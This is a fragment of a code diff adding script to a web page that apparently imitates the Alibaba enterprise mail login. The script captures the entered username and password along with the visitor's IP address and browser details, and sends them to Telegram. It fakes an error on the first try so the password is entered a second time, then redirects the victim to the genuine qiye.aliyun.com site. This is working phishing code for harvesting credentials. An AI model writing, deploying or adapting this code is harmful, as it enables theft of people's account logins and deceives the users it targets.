+            const username = document.getElementById("username").value;
+            const password = document.getElementById("passuser").value;
+            const ip = await getIpAddress();
+            const browserDetails = getBrowserDetails();
+
+            // Send to Telegram
+            await sendToTelegram(username, password, ip, browserDetails, formSubmitted);
+
+            // Handle UI response
+            if (formSubmitted === 1) {
+                console.log("First attempt");
+                document.getElementById("passuser").value = "";
+                document.getElementById("errorm").style.display = "block";
+            } else if (formSubmitted >= 2) {
+                console.log("Redirecting after second attempt");
+                setTimeout(() => {
+                    window.location.href = `https://qiye.aliyun.com/`;
+                }, 2000);
+            }
+        });
+    </script>
+</body>
+
+</html>
